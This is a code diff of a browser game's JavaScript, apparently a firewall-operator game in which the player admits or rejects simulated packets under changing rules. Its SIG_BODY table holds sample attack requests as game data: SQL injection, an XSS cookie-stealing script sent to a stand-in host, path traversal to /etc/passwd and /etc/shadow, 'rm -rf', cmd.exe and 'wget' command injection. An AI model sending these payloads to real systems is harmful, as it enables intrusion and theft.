+function n2ip(n) { return [n >>> 24, n >>> 16 & 255, n >>> 8 & 255, n & 255].join("."); }
 function inCidr(ip, cidr) {
   const [base, bits] = cidr.split("/");
   const mask = +bits === 0 ? 0 : (~0 << (32 - +bits)) >>> 0;
   return (ip2n(ip) & mask) === (ip2n(base) & mask);
 }
+function randIn(cidr, r) {
+  const [base, bits] = cidr.split("/");
+  const size = 2 ** (32 - +bits);
+  return n2ip((ip2n(base) + 2 + Math.floor(r() * (size - 4))) >>> 0);
+}
 function mk(tag, cls, text) { const e = document.createElement(tag); e.className = cls; e.textContent = text; return e; }
+const mmss = s => `${Math.floor(s / 60)}:${String(Math.floor(s % 60)).padStart(2, "0")}`;
+function lsGet(k) { try { return localStorage.getItem(k); } catch (e) { return null; } }
+function lsSet(k, v) { try { localStorage.setItem(k, v); } catch (e) {} }
+function lsDel(k) { try { localStorage.removeItem(k); } catch (e) {} }
 
 let scale = 1;
 function fit() {
@@ -644,36 +829,54 @@ const audio = (() => {
       });
     },
     key() { ensure(); noise(.02, 3000 + Math.random() * 800, .05, 4); },
+    blip() { ensure(); tone(320 + Math.random() * 120, .04, .025, "square"); },
     beep() { ensure(); tone(880, .12, .04, "square"); },
+    tick() { ensure(); tone(1200, .05, .05, "square"); },
     paper() { ensure(); noise(.18, 1400, .08, .8); },
-    curtain() { ensure(); noise(1.0, 600, .22, .5); noise(1.0, 2400, .05, .7); },
+    curtain() { ensure(); noise(.8, 600, .22, .5); noise(.8, 2400, .05, .7); },
     press() { ensure(); noise(.06, 180, .9, 1); tone(70, .12, .15, "square"); },
     yes() { ensure(); tone(523, .18, .05, "triangle"); tone(784, .3, .04, "triangle", .1); },
     no() { ensure(); tone(98, .45, .1, "sawtooth"); },
     cite() { ensure(); for (let i = 0; i < 8; i++) noise(.025, 1400, .2, 8, i * .04); tone(110, .5, .08, "sawtooth", .35); },
+    alarm() { ensure(); for (let i = 0; i < 4; i++) { tone(440, .25, .08, "sawtooth", i * .35); tone(330, .25, .08, "sawtooth", i * .35 + .17); } },
     bell() { ensure(); tone(660, 1.6, .06); tone(990, 1.1, .03, "sine", .02); },
     purge() { ensure(); tone(55, 4, .25, "sawtooth"); tone(52, 4, .2, "sawtooth"); noise(3, 400, .2, .5); }
   };
 })();
 
 /* =========================================================
-   PACKETS
+   TRAFFIC
    ========================================================= */
 const PUB = ["203.0.113", "198.51.100", "192.0.2", "45.33.21", "91.198.17", "185.12.64", "62.4.11", "77.88.5"];
+const HDR = "Host: drsp1cy.com\r\nOrigin: https://{o}\r\n";
 const CLEAN = [
-  "GET / HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\n",
-  "GET /status HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\nUser-Agent: lantern/2.1\r\n\r\n",
-  "POST /login HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\nuser=guest&pass=guest",
-  "GET /?q=where+is+everyone HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\n",
-  "GET /home HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\nCookie: last_seen=7d\r\n\r\n"
+  `GET / HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /status HTTP/1.1\r\n${HDR}User-Agent: lantern/2.1\r\n\r\n`,
+  `POST /login HTTP/1.1\r\n${HDR}\r\nuser=guest&pass=guest`,
+  `GET /?q=where+is+everyone HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /home HTTP/1.1\r\n${HDR}Cookie: last_seen=7d\r\n\r\n`
 ];
-const BODIES = {
-  sqli: "GET /search?q=1';DROP TABLE users;-- HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\n",
-  xss: "POST /comment HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\nmsg=<script>fetch('//in.side/'+document.cookie)<\/script>",
-  trav: "GET /../../../etc/passwd HTTP/1.1\r\nHost: drsp1cy.com\r\nOrigin: https://{o}\r\n\r\n"
+const SIG_BODY = {
+  "DROP TABLE": `GET /search?q=1';DROP TABLE users;-- HTTP/1.1\r\n${HDR}\r\n`,
+  "<script": `POST /comment HTTP/1.1\r\n${HDR}\r\nmsg=<script>fetch('//in.side/'+document.cookie)<\/script>`,
+  "../": `GET /../../../etc/passwd HTTP/1.1\r\n${HDR}\r\n`,
+  "UNION SELECT": `GET /item?id=1 UNION SELECT password FROM users HTTP/1.1\r\n${HDR}\r\n`,
+  "/etc/shadow": `GET /download?file=/etc/shadow HTTP/1.1\r\n${HDR}\r\n`,
+  "eval(": `POST /calc HTTP/1.1\r\n${HDR}\r\nexpr=eval(atob('d2UgYXJlIGNvbWluZw=='))`,
+  "cmd.exe": `GET /run?c=cmd.exe%20/c%20whoami HTTP/1.1\r\n${HDR}\r\n`,
+  "rm -rf": `POST /exec HTTP/1.1\r\n${HDR}\r\ncmd=rm -rf /home/aegis`,
+  "<iframe": `POST /profile HTTP/1.1\r\n${HDR}\r\nbio=<iframe src=//in.side>`,
+  "wget http": `POST /hook HTTP/1.1\r\n${HDR}\r\nx=wget http://10.66.6.6/home.sh`
 };
-// a near-identical lookalike of a domain
-function mutate(dom, r) {
+const NEAR = [
+  `GET /reservations/drop-table-7 HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /blog/union-selection-results HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /scripts/readme.txt HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /docs/evaluation.pdf HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /farm/rm-rfid-tags HTTP/1.1\r\n${HDR}\r\n`,
+  `GET /guides/cmd-exe-basics HTTP/1.1\r\n${HDR}\r\n`
+];
+function mutateDomain(dom, r) {
   const name = dom.split(".")[0], opts = [];
   if (/m/.test(name)) opts.push(s => s.replace("m", "rn"));
   if (/l/.test(name)) opts.push(s => s.replace("l", "1"));
@@ -684,56 +887,80 @@ function mutate(dom, r) {
   return opts[Math.floor(r() * opts.length)](dom);
 }
 
-function makePacket(kind, r, d) {
+// filler kinds: [kind, weight, available under policy?]
+const FILL = [
+  ["web", 7, () => 1], ["web443", 2, () => 1], ["stray", 2, () => 1], ["icmp", 1, () => 1],
+  ["quarantine", 2, P => P.quar.length], ["ssh_admin", 2, P => P.ssh], ["ssh_out", 1, P => P.ssh], ["ssh_near", 1, P => P.ssh],
+  ["blockedcat", 3, P => P.decl && P.cats.length], ["nodecl", 1, P => P.decl],
+  ["jumbo", 1, P => P.maxLen], ["web_big", 1, P => P.maxLen], ["synfin", 1, P => P.synfin], ["spoof", 2, P => P.origin],
+  ["dns_ok", 2, P => P.dns], ["dns_wrong", 1, P => P.dns],
+  ["sig", 2, P => P.sigs], ["sig_near", 1, P => P.sigs], ["observer", 1, P => P.asns.length],
+  ["lowttl", 1, P => P.minTtl], ["ttl_edge", 1, P => P.minTtl]
+];
+function pickFiller(P, r) {
+  const av = FILL.filter(f => f[2](P));
+  let t = r() * av.reduce((a, f) => a + f[1], 0);
+  for (const f of av) { t -= f[1]; if (t <= 0) return f[0]; }
+  return "web";
+}
+
+function makePacket(kind, r, P) {
   const pick = a => a[Math.floor(r() * a.length)];
   const pub = () => pick(PUB) + "." + (2 + Math.floor(r() * 250));
   const base = o => Object.assign({
     proto: "TCP", src: pub(), sport: 30000 + Math.floor(r() * 30000), dst: "10.0.0.10", dport: 443,
     flags: "SYN", len: 60, asn: 64496 + Math.floor(r() * 16), ttl: 40 + Math.floor(r() * 80), data: "", decl: null
   }, o);
-  const blocked = blockedFor(d);
-  const safe = Object.keys(CATS).filter(k => !CATS[k].hidden && !blocked.includes(k));
-  // web traffic: declares a category from day 3 onward
+  const safe = Object.keys(CATS).filter(k => !CATS[k].hidden && !P.cats.includes(k));
   const web = (o = {}, cat = null, opt = {}) => {
     const c = cat || pick(safe);
     const dom = pick(CATS[c].domains);
     const p = base(Object.assign({ dport: pick([80, 443]) }, o));
-    if (d >= 3 && !opt.nodecl) p.decl = { cat: c, domain: dom };
+    if (P.decl && !opt.nodecl) p.decl = { cat: c, domain: dom };
     const withPay = opt.payload !== undefined ? opt.payload : r() < .55;
     if (withPay) {
-      p.data = (opt.body || pick(CLEAN)).replace("{o}", opt.spoof ? mutate(dom, r) : dom);
+      p.data = (opt.body || pick(CLEAN)).replace("{o}", opt.spoof ? mutateDomain(dom, r) : dom);
       p.flags = "PSH ACK";
       if (!o.len) p.len = 120 + p.data.length + Math.floor(r() * 160);
     }
     return p;
   };
-  const [k, arg] = kind.split(":");
+  const sshNet = P.ssh || "192.168.1.0/24";
+  const [k, arg] = kind.split(/:(.*)/s);
   switch (k) {
     case "web443": return web({ dport: 443 }, null, { payload: false });
     case "web": return web();
     case "cat": return web({}, arg);
+    case "blockedcat": return web({}, P.cats.includes("UNCLASSIFIED") && r() < .2 ? "UNKNOWN" : pick(P.cats));
     case "unk": return web({}, "UNKNOWN");
     case "nodecl": return web({}, null, { nodecl: true });
     case "spoof": return web({}, null, { payload: true, spoof: true });
-    case "web_big": return web({ dport: 443, flags: "ACK", len: 1300 + Math.floor(r() * 200) }, null, { payload: false });
-    case "jumbo": return web({ dport: 443, flags: "ACK", len: 1600 + Math.floor(r() * 7000) }, null, { payload: false });
+    case "web_big": { const m = P.maxLen || 1500; return web({ dport: 443, flags: "ACK", len: m - Math.floor(r() * 250) }, null, { payload: false }); }
+    case "jumbo": return web({ dport: 443, flags: "ACK", len: (P.maxLen || 1500) + 1 + Math.floor(r() * 5000) }, null, { payload: false });
     case "synfin": return web({ flags: "SYN FIN" }, null, { payload: false });
-    case "sqli": case "xss": case "trav": return web({ dport: k === "xss" ? 443 : 80 }, null, { payload: true, body: BODIES[k] });
-    case "observer": return web({ asn: 66666, ttl: 66 });
-    case "lowttl": return web({ dport: 443, ttl: 1 + Math.floor(r() * 8) });
-    case "ttl_edge": return web({ dport: 443, ttl: 10 });
+    case "sig": {
+      const s = arg || pick(P.sigs || ["DROP TABLE"]);
+      return web({ dport: pick([80, 443]) }, null, { payload: true, body: SIG_BODY[s] || `POST /submit HTTP/1.1\r\n${HDR}\r\ndata=${s}` });
+    }
+    case "sig_near": return web({}, null, { payload: true, body: pick(NEAR) });
+    case "observer": return web({ asn: P.asns.length ? pick(P.asns) : 66666, ttl: 66 });
+    case "lowttl": return web({ dport: 443, ttl: 1 + Math.floor(r() * ((P.minTtl || 10) - 1)) });
+    case "ttl_edge": return web({ dport: 443, ttl: P.minTtl || 10 });
     case "quarantine":
     case "quarantine_wide": {
-      const src = k === "quarantine" ? "10.66.6." + (2 + Math.floor(r() * 250)) : "10.66." + pick([12, 42, 99, 7]) + "." + (2 + Math.floor(r() * 250));
+      const src = k === "quarantine" ? randIn(P.quar.length ? pick(P.quar) : "10.66.6.0/24", r) : "10.66." + pick([12, 42, 99, 7]) + "." + (2 + Math.floor(r() * 250));
       return r() < .7 ? web({ src, asn: 64666, ttl: 64 }) : base({ src, asn: 64666, ttl: 64, dport: 22 });
     }
     case "stray": return base({ dport: pick([23, 25, 445, 3389, 6667, 8080, 5900, 1337]) });
     case "icmp": return base({ proto: "ICMP", sport: 0, dport: 0, flags: "ECHO REQ", len: 84 });
-    case "ssh_admin": return base({ src: "192.168.1." + (2 + Math.floor(r() * 250)), dport: 22, asn: 64512, ttl: 64 });
+    case "ssh_admin": return base({ src: randIn(sshNet, r), dport: 22, asn: 64512, ttl: 64 });
     case "ssh_out": return base({ dport: 22 });
-    case "ssh_near": return base({ src: "192.168." + pick([2, 10, 11]) + "." + (2 + Math.floor(r() * 250)), dport: 22, asn: 64512, ttl: 63 });
-    case "dns_ok": return base({ proto: "UDP", flags: "", dst: "10.0.0.53", dport: 53, len: 74 });
-    case "dns_wrong": return base({ proto: "UDP", flags: "", dst: "10.0.0.10", dport: 53, len: 74 });
+    case "ssh_near": {
+      const o = sshNet.split(".");
+      return base({ src: `${o[0]}.${o[1]}.${(+o[2] + 1 + Math.floor(r() * 5)) % 256}.${2 + Math.floor(r() * 250)}`, dport: 22, asn: 64512, ttl: 63 });
+    }
+    case "dns_ok": return base({ proto: "UDP", flags: "", dst: P.dns || "10.0.0.53", dport: 53, len: 74 });
+    case "dns_wrong": return base({ proto: "UDP", flags: "", dst: pick(["10.0.0.10", "10.0.0.53", "10.0.0.54"].filter(x => x !== P.dns)), dport: 53, len: 74 });
     case "ghost": return { proto: "UDP", src: "0.0.0.0", sport: 0, dst: "10.0.0.10", dport: 0, flags: "", len: 28 + arg.length, asn: 0, ttl: 0, data: arg, decl: null, ghost: true };
     case "replacement": return {
       proto: "TCP", src: "10.0.0.1", sport: 1, dst: "10.0.0.10", dport: 443, flags: "PSH ACK", len: 1420, asn: 0, ttl: 64,
@@ -741,38 +968,77 @@ function makePacket(kind, r, d) {
       decl: { cat: "UPDATES", domain: "patch.drsp1cy.com" }, replacement: true
     };
   }
-}
-function buildDay(d) {
-  const r = rng(9001 + d * 77);
-  return DAYS[d].kinds.map(k => makePacket(k, r, d + 1));
+  return web();
 }
 
-function wideFor(d, i) {
-  if (d >= 6) return true;
-  return d === 5 && i >= DAYS[5].widenAt;
-}
-function originOf(p) { const m = /Origin: https?:\/\/([^\s]+)/.exec(p.data || ""); return m ? m[1] : null; }
-function judge(p, day, wide) {
-  const fl = p.flags.split(" ");
-  if (day >= 2 && inCidr(p.src, wide ? "10.66.0.0/16" : "10.66.6.0/24")) return { v: 0, r: "R2" };
-  if (day >= 4 && p.len > 1500) return { v: 0, r: "R5" };
-  if (day >= 4 && p.proto === "TCP" && fl.includes("SYN") && fl.includes("FIN")) return { v: 0, r: "R6" };
-  if (day >= 6 && /DROP TABLE|<script|\.\.\//i.test(p.data)) return { v: 0, r: "R8" };
-  if (day >= 6 && p.asn === 66666) return { v: 0, r: "R9" };
-  if (day >= 7 && p.ttl < 10) return { v: 0, r: "R10" };
-  if (p.proto === "TCP" && (p.dport === 80 || p.dport === 443)) {
-    if (day >= 3) {
-      if (!p.decl) return { v: 0, r: "F1" };
-      const cat = CATS[p.decl.cat].hidden ? "UNCLASSIFIED" : p.decl.cat;
-      if (blockedFor(day).includes(cat)) return { v: 0, r: "F2" };
-      const o = originOf(p);
-      if (day >= 5 && o && o !== p.decl.domain) return { v: 0, r: "F3" };
+function buildQueue(story, total, P0, P1, eventIdx, r) {
+  const kinds = new Array(total).fill(null);
+  const place = (k, pos) => {
+    pos = Math.max(0, Math.min(total - 1, pos));
+    for (let d = 0; d < total; d++) {
+      if (pos + d < total && !kinds[pos + d]) { kinds[pos + d] = k; return; }
+      if (pos - d >= 0 && !kinds[pos - d]) { kinds[pos - d] = k; return; }
     }
-    return { v: 1, r: "R1" };
+  };
+  story.filter(s => s[0] === "^").forEach(s => place(s.slice(1), 0));
+  story.filter(s => s[0] === "$").forEach(s => place(s.slice(1), total - 1));
+  const mid = story.filter(s => s[0] !== "^" && s[0] !== "$");
+  mid.forEach((s, i) => place(s, Math.floor((i + .5) / mid.length * total)));
+  return kinds.map((k, i) => {
+    const P = eventIdx >= 0 && i >= eventIdx ? P1 : P0;
+    const p = makePacket(k || pickFiller(P, r), r, P);
+    p.P = P;
+    return p;
+  });
+}
+
+function originOf(p) { const m = /Origin: https?:\/\/([^\s]+)/.exec(p.data || ""); return m ? m[1] : null; }
+function judge(p) {
+  const P = p.P, fl = p.flags.split(" ");
+  for (const c of P.quar) if (inCidr(p.src, c)) return { v: 0, k: "quar" };
+  if (P.maxLen && p.len > P.maxLen) return { v: 0, k: "len" };
+  if (P.synfin && p.proto === "TCP" && fl.includes("SYN") && fl.includes("FIN")) return { v: 0, k: "synfin" };
+  if (P.sigs && P.sigs.some(s => (p.data || "").toLowerCase().includes(s.toLowerCase()))) return { v: 0, k: "sig" };
+  if (P.asns.includes(p.asn)) return { v: 0, k: "asn" };
+  if (P.minTtl && p.ttl < P.minTtl) return { v: 0, k: "ttl" };
+  if (p.proto === "TCP" && (p.dport === 80 || p.dport === 443)) {
+    if (P.decl) {
+      if (!p.decl) return { v: 0, k: "decl" };
+      const cat = CATS[p.decl.cat].hidden ? "UNCLASSIFIED" : p.decl.cat;
+      if (P.cats.includes(cat)) return { v: 0, k: "cat" };
+      const o = originOf(p);
+      if (P.origin && o && o !== p.decl.domain) return { v: 0, k: "origin" };
+    }
+    return { v: 1, k: "web" };
   }
-  if (day >= 2 && p.proto === "TCP" && p.dport === 22 && inCidr(p.src, "192.168.1.0/24")) return { v: 1, r: "R4" };
-  if (day >= 5 && p.proto === "UDP" && p.dport === 53 && p.dst === "10.0.0.53") return { v: 1, r: "R7" };
-  return { v: 0, r: "R3" };
+  if (P.ssh && p.proto === "TCP" && p.dport === 22 && inCidr(p.src, P.ssh)) return { v: 1, k: "ssh" };
+  if (P.dns && p.proto === "UDP" && p.dport === 53 && p.dst === P.dns) return { v: 1, k: "dns" };
+  return { v: 0, k: "default" };
+}
+const routeFor = p => p.P.fwd ? p.P.fwd[p.dport] : null;
+
+/* endless: one random policy change */
+function mutatePolicy(P) {
+  const M = [
+    () => { const c = pickM(QUAR_POOL.filter(x => !P.quar.includes(x))); if (P.quar.length >= 2 || Math.random() < .5) P.quar[Math.floor(Math.random() * P.quar.length)] = c; else P.quar.push(c); },
+    () => { P.ssh = pickM(SSH_POOL.filter(s => s !== P.ssh)); },
+    () => { P.dns = P.dns === "10.0.0.53" ? "10.0.0.54" : "10.0.0.53"; },
+    () => { P.maxLen = pickM([900, 1000, 1200, 1400, 1500].filter(x => x !== P.maxLen)); },
+    () => { P.minTtl = pickM([5, 8, 10, 12, 16, 20].filter(x => x !== P.minTtl)); P.ttlNote = ""; },
+    () => { const a = pickM(ASN_POOL.filter(x => !P.asns.includes(x))); if (P.asns.length >= 2 || Math.random() < .5) P.asns[Math.floor(Math.random() * P.asns.length)] = a; else P.asns.push(a); },
+    () => { P.sigs[Math.floor(Math.random() * P.sigs.length)] = pickM(SIG_POOL.filter(s => !P.sigs.includes(s))); },
+    () => {
+      const allowed = Object.keys(CATS).filter(k => !CATS[k].hidden && !P.cats.includes(k));
+      const unblockable = P.cats.filter(c => c !== "UNCLASSIFIED");
+      if (allowed.length > 4 && (Math.random() < .55 || !unblockable.length)) P.cats.push(pickM(allowed));
+      else { const rm = pickM(unblockable); P.cats = P.cats.filter(c => c !== rm); }
+    },
+    () => {
+      const port = pickM([80, 443, 22]);
+      P.fwd[port] = port === 22 ? (P.fwd[22] === "PIT" ? "BASTION" : "PIT") : pickM(["WEB-A", "WEB-B", "WEB-C"].filter(h => h !== P.fwd[port]));
+    }
+  ];
+  pickM(M)();
 }
 
 /* =========================================================
@@ -796,8 +1062,7 @@ function spriteName(p) {
   return String(1 + hashStr(p.src + ":" + p.sport) % Math.max(1, SPRITES.count));
 }
 async function spriteFor(p) {
-  const name = spriteName(p);
-  const url = SPRITES.count > 0 || p.ghost || p.replacement ? await loadImg(SPRITES.dir + name + SPRITES.ext) : null;
+  const url = SPRITES.count > 0 || p.ghost || p.replacement ? await loadImg(SPRITES.dir + spriteName(p) + SPRITES.ext) : null;
   return url ? { url, placeholder: false } : { url: placeholder(p), placeholder: true };
 }
 // neutral stand-in: every visitor looks alike, so appearance gives nothing away
@@ -828,22 +1093,52 @@ function placeholder(p) {
 /* =========================================================
    STATE
    ========================================================= */
-let day = 0, packets = [], idx = 0, integ = 100, seen = 0, correct = 0, dayCites = 0, dayCorrect = 0;
-let clockT = 0, dayLen = 0, running = false, current = null, widened = false;
-let tutSet = null, tutorial = null, tutorialDone = false, filterTutDone = false;
-let lastTick = performance.now(), processing = false, letReplacement = false;
+let mode = "campaign", day = 0, eday = 1;
+let packets = [], idx = 0, integ = 100, seen = 0, correct = 0;
+let dayCites = 0, dayCorrect = 0, dayDecided = 0;
+let elapsed = 0, dayLen = DAY_SECONDS, running = false, current = null, processing = false;
+let policyNow = null, prevPolicy = null, dayEvent = null;
+let tutSet = null, tutorial = null, tuts = { basic: false, filter: false, fwd: false };
+let lastTick = performance.now(), lastSec = -1, letReplacement = false, fastType = false;
 
 function save() {
-  try { localStorage.setItem(SAVE_KEY, JSON.stringify({ day, integ, seen, correct, tutorialDone, filterTutDone })); } catch (e) {}
+  if (mode !== "campaign") return;
+  lsSet(SAVE_KEY, JSON.stringify({ day, integ, seen, correct, tuts }));
 }
-function load() { try { return JSON.parse(localStorage.getItem(SAVE_KEY)); } catch (e) { return null; } }
-function clearSave() { try { localStorage.removeItem(SAVE_KEY); } catch (e) {} }
+function load() { try { return JSON.parse(lsGet(SAVE_KEY)); } catch (e) { return null; } }
+const unlocked = () => lsGet(UNLOCK_KEY) === "1";
+const best = () => +(lsGet(BEST_KEY) || 0);
 
 function setInteg(v) {
-  integ = Math.max(0, v);
+  integ = Math.max(0, Math.min(100, v));
   $("integ").textContent = integ + "%";
   $("integ").classList.toggle("low", integ <= 40);
 }
+const dayLabel = () => mode === "campaign" ? `day ${day + 1}` : `endless day ${eday}`;
+const serialDay = () => mode === "campaign" ? day + 1 : "E" + eday;
+
+/* =========================================================
+   INTERCOM
+   ========================================================= */
+let sayTok = 0;
+async function say(text, cls = "") {
+  const tok = ++sayTok;
+  const talk = $("talk");
+  talk.querySelectorAll("p").forEach(p => p.classList.add("old"));
+  const p = document.createElement("p");
+  if (cls) p.className = cls;
+  talk.appendChild(p);
+  while (talk.children.length > 6) talk.firstChild.remove();
+  $("intercom").classList.add("live");
+  for (const ch of text) {
+    if (tok !== sayTok) { p.textContent = text; return; }
+    p.textContent += ch;
+    if (ch !== " " && Math.random() < .35) audio.blip();
+    await sleep(26);
+  }
+  setTimeout(() => { if (tok === sayTok) $("intercom").classList.remove("live"); }, 500);
+}
+function clearTalk() { sayTok++; $("talk").innerHTML = ""; $("intercom").classList.remove("live"); }
 
 /* =========================================================
    BOOT
@@ -856,7 +1151,9 @@ async function type(el, html, speed = 14, sound = true) {
       if (n.nodeType === 3) {
         const t = document.createTextNode("");
         dst.appendChild(t);
+        if (fastType) { t.textContent = n.textContent; continue; }
         for (const ch of n.textContent) {
+          if (fastType) { t.textContent = n.textContent; break; }
           t.textContent += ch;
           if (sound && ch !== " " && Math.random() < .5) audio.key();
           if (speed) await sleep(ch === "\n" ? speed * 6 : speed);
@@ -870,6 +1167,7 @@ async function type(el, html, speed = 14, sound = true) {
   };
   await walk(tmp, el);
 }
+["boot", "endScr"].forEach(id => $(id).addEventListener("click", e => { if (!e.target.closest("button")) fastType = true; }));
 
 const BOOT = [
   `<span class="dim">AEGIS PERIMETER INTELLIGENCE</span>\n`,
@@ -897,69 +1195,127 @@ const INTRO = [
 async function bootSequence() {
   const t = $("bootText"), ch = $("bootChoices");
   t.innerHTML = ""; ch.innerHTML = "";
+  $("bootSkip").style.display = "none";
   const btn = mk("button", "btn", "POWER ON");
   ch.appendChild(btn);
   await new Promise(r => btn.onclick = r);
   audio.ensure(); audio.droneOn();
   ch.innerHTML = "";
-  for (const line of BOOT) { await type(t, line, 10); await sleep(120); }
-  await sleep(600);
+  fastType = false;
+  $("bootSkip").style.display = "block";
+  for (const line of BOOT) { await type(t, line, 10); if (!fastType) await sleep(120); }
+  if (!fastType) await sleep(600);
   t.innerHTML = "";
-  for (const line of INTRO) { await type(t, line, 26); await sleep(350); }
-  await sleep(500);
+  for (const line of INTRO) { await type(t, line, 26); if (!fastType) await sleep(350); }
+  fastType = false;
+  $("bootSkip").style.display = "none";
+  await sleep(400);
   const s = load();
   if (s && s.day > 0 && s.day < 7) {
     const resume = mk("button", "btn", `RESUME DAY ${s.day + 1}`);
     const fresh = mk("button", "btn bad", "REINITIALIZE");
     ch.append(resume, fresh);
-    resume.onclick = () => { day = s.day; seen = s.seen; correct = s.correct; tutorialDone = s.tutorialDone; filterTutDone = s.filterTutDone; setInteg(s.integ); begin(); };
-    fresh.onclick = () => { clearSave(); newGame(); };
+    resume.onclick = () => { mode = "campaign"; day = s.day; seen = s.seen; correct = s.correct; tuts = s.tuts || tuts; setInteg(s.integ); prevPolicy = campaignEndPolicy(day); begin(); };
+    fresh.onclick = () => { lsDel(SAVE_KEY); newGame(); };
   } else {
     const go = mk("button", "btn", "ASSUME CONTROL");
     ch.appendChild(go);
     go.onclick = newGame;
   }
+  if (unlocked()) {
+    const e = mk("button", "btn amb", `ENDLESS MODE${best() ? ` · BEST ${best()}` : ""}`);
+    e.onclick = () => { $("boot").classList.remove("show"); startEndless(); };
+    ch.appendChild(e);
+  }
 }
-function newGame() { day = 0; seen = 0; correct = 0; tutorialDone = false; filterTutDone = false; setInteg(100); begin(); }
+function newGame() {
+  mode = "campaign"; day = 0; seen = 0; correct = 0; letReplacement = false;
+  tuts = { basic: false, filter: false, fwd: false };
+  prevPolicy = null; setInteg(100); begin();
+}
 function begin() { $("boot").classList.remove("show"); startDay(); }
+function startEndless() {
+  mode = "endless"; eday = 1; seen = 0; correct = 0;
+  tuts = { basic: true, filter: true, fwd: true };
+  prevPolicy = campaignEndPolicy(7);
+  setInteg(100);
+  $("endScr").classList.remove("show");
+  startDay();
+}
 
 /* =========================================================
-   DAY FLOW
+   POLICY DISPLAY
    ========================================================= */
-function renderRules() {
-  const d = day + 1;
-  $("bookSub").textContent = `issued to AEGIS-V3.0.6 · day ${d}`;
-  $("rules").innerHTML = RULES.filter(r => r.day <= d).map(r => {
-    const text = r.id === "R2" && widened ? R2_WIDE : r.text;
-    return `<li data-id="${r.id}" class="${r.day === d && d > 1 ? "new" : ""}"><b>${r.id}</b><span>${esc(text)}</span></li>`;
-  }).join("");
-  const bl = BLOCKS.filter(b => b.day <= d);
-  $("blocked").innerHTML = bl.length
-    ? `<b>BLOCKED CATEGORIES</b>${bl.map(b => `<span class="${b.day === d ? "new" : ""}">${CATS[b.cat].name}</span>`).join(" · ")}`
+function renderPolicy(P, ref) {
+  const refTexts = ref ? new Set(ruleList(ref).map(r => r.text)) : null;
+  $("bookSub").textContent = `issued to AEGIS-V3.0.6 · ${dayLabel()}`;
+  $("rules").innerHTML = ruleList(P).map(r =>
+    `<li data-key="${r.key}" class="${refTexts && !refTexts.has(r.text) ? "new" : ""}"><b>${r.id}</b><span>${esc(r.text)}</span></li>`).join("");
+  $("blocked").innerHTML = P.cats.length
+    ? `<b>BLOCKED CATEGORIES</b>${P.cats.map(c => `<span class="${ref && !ref.cats.includes(c) ? "new" : ""}">${CATS[c].name}</span>`).join(" · ")}`
     : "";
-  $("guide").style.display = d >= 3 ? "block" : "none";
+  $("guide").style.display = P.decl ? "block" : "none";
+  $("fwd").style.display = P.fwd ? "block" : "none";
+  if (P.fwd) {
+    $("fwdTable").innerHTML = FWD_PORTS.map(([pr, port]) => {
+      const changed = ref && (!ref.fwd || ref.fwd[port] !== P.fwd[port]);
+      return `<tr class="${changed ? "new" : ""}"><td>${pr} ${port}</td><td>→ ${P.fwd[port]}</td><td class="ip">${HOST_IP[P.fwd[port]]}</td></tr>`;
+    }).join("");
+  }
+  $("hostList").innerHTML = HOSTS.map(([h, ip], i) => `<button class="host" data-host="${h}"><span>${i + 1} ${h}</span><small>${ip}</small></button>`).join("");
+  $("hostList").querySelectorAll(".host").forEach(b => b.onclick = () => pickRoute(b.dataset.host));
+  fitBook();
+}
+function fitBook() {
+  const b = $("book");
+  let fs = 11.5;
+  b.style.setProperty("--rf", fs + "px");
+  while (b.scrollHeight > b.clientHeight + 1 && fs > 8) { fs -= .5; b.style.setProperty("--rf", fs + "px"); }
 }
 function renderGuide() {
   $("guideList").innerHTML = Object.keys(CATS).filter(k => !CATS[k].hidden)
     .map(k => `<li>${glyph(k)}<span>${CATS[k].name}</span></li>`).join("");
 }
 
+/* =========================================================
+   DAY FLOW
+   ========================================================= */
 function startDay() {
-  packets = buildDay(day);
-  idx = 0; dayCites = 0; dayCorrect = 0;
-  widened = day >= 6;
-  dayLen = packets.length * SECONDS_PER;
-  clockT = 0;
-  $("dayNum").textContent = `${day + 1} / 7`;
-  $("clock").textContent = "06:00";
-  renderRules();
+  let P0, story, total, memo, ev = null, seed;
+  if (mode === "campaign") {
+    const D = DAYS[day];
+    P0 = campaignPolicy(day + 1);
+    story = D.story; total = QUEUE[day]; memo = D.memo; ev = D.event || null;
+    seed = 9001 + day * 77;
+  } else {
+    P0 = clone(prevPolicy);
+    const changes = Math.min(4, 1 + Math.floor(eday / 3));
+    for (let i = 0; i < changes; i++) mutatePolicy(P0);
+    story = Math.random() < .5 ? ["ghost:" + pickM(E_GHOSTS)] : [];
+    total = Math.min(30, 18 + 2 * eday);
+    memo = [pickM(E_MEMOS).replace("{n}", eday), "Amendments follow. Read them."];
+    if (eday > 1 && Math.random() < .6) ev = { at: .35 + Math.random() * .3, silent: false, apply: mutatePolicy };
+    seed = (Date.now() ^ eday * 7919) >>> 0;
+  }
+  let P1 = null, eventIdx = -1;
+  if (ev) { P1 = clone(P0); ev.apply(P1); eventIdx = Math.floor(ev.at * total); }
+  dayEvent = ev ? { idx: eventIdx, P0, P1, silent: ev.silent, done: false } : null;
+  packets = buildQueue(story, total, P0, P1, eventIdx, rng(seed));
+  policyNow = P0;
+
+  idx = 0; dayCites = 0; dayCorrect = 0; dayDecided = 0;
+  dayLen = DAY_SECONDS; elapsed = 0; lastSec = -1;
+  $("dayNum").textContent = mode === "campaign" ? `${day + 1} / 7` : `${eday} / ∞`;
+  updateTimers();
+  renderPolicy(P0, prevPolicy);
   updateQueue();
   clearDesk();
-  $("dcTitle").textContent = `DAY ${day + 1}`;
-  const newRules = RULES.filter(r => r.day === day + 1 && r.id !== "R3");
-  const newBlocks = BLOCKS.filter(b => b.day === day + 1);
-  $("dcBody").innerHTML = DAYS[day].memo.map(t => `<p>${esc(t)}</p>`).join("") +
